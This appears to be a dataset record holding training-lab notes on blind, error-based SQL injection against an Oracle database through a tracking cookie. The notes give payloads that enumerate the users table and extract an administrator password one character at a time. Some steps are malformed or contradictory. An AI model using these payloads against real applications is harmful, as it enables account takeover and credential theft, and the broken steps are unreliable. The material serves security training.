@@ -1,0 +1,18 @@
+id: wsa/sql-injection/lab-12/notes.txt
+title: Notes
+category: Payloads
+tool: null
+vuln_class: Sql Injection
+tags:
+- wsa
+- sql-injection
+source_repo: Web-Security-Academy-Series
+source_path: sql-injection/lab-12/notes.txt
+source_url: https://github.com/LinuxUser255/Web-Security-Academy-Series/blob/main/sql-injection/lab-12/notes.txt
+source_license: GPL-3.0-or-later
+upstream_hash: 65708d60005f68f2a49d1db5b623d53d13814ff5d1799dd184b5bf6853fb76bf
+ingest_hash: b5b4f6ab7e90c762f6435756ffd3bf483976b28bc392205ba622befdb3494a29
+canonical: false
+flagged_for_review: false
+pending_upstream_hash: ''
+body_md: "Lab #12 - Blind SQL injection with conditional errors\n\nVulnerable parameter - tracking cookie\n\nEnd Goals:\n- Output the administrator password\n- Login as the administrator user\n\nAnalysis:\n\n1) Prove that parameter is vulnerable\n\n' || (select '' from dual) || ' -> oracle database\n\n' || (select '' from dualfiewjfow) || ' -> error\n\n2) Confirm that the users table exists in the database\n\n' || (select '' from users where rownum =1) || ' \n-> users table exists\n\n3) Confirm that the administrator user exists in the users table\n' || (select '' from users where username='administrator') || ' \n\n' || (select CASE WHEN (1=0) THEN TO_CHAR(1/0) ELSE '' END FROM dual) || ' \n\n' || (select CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users where username='administrator') || ' \n-> Internal server error -> administrator user exists\n\n' || (select CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users where username='fwefwoeijfewow') || ' \n-> 200 response -> user does not exist in database\n\n4) Determine length of password\n\n' || (select CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users where username='administrator' and LENGTH(password)>19) || ' \n-> 200 response at 50 -> length of password is less than 50\n-> 20 characters\n\n5) Output the administrator password\n\n' || (select CASE WHEN (1=1) THEN TO_CHAR(1/0) ELSE '' END FROM users where username='administrator' and substr(password,,1)='a') || ' \n-> w is not the first character of the password\n\nwjuc497wl6szhbtf0cbf\n\nscript.py <url>"
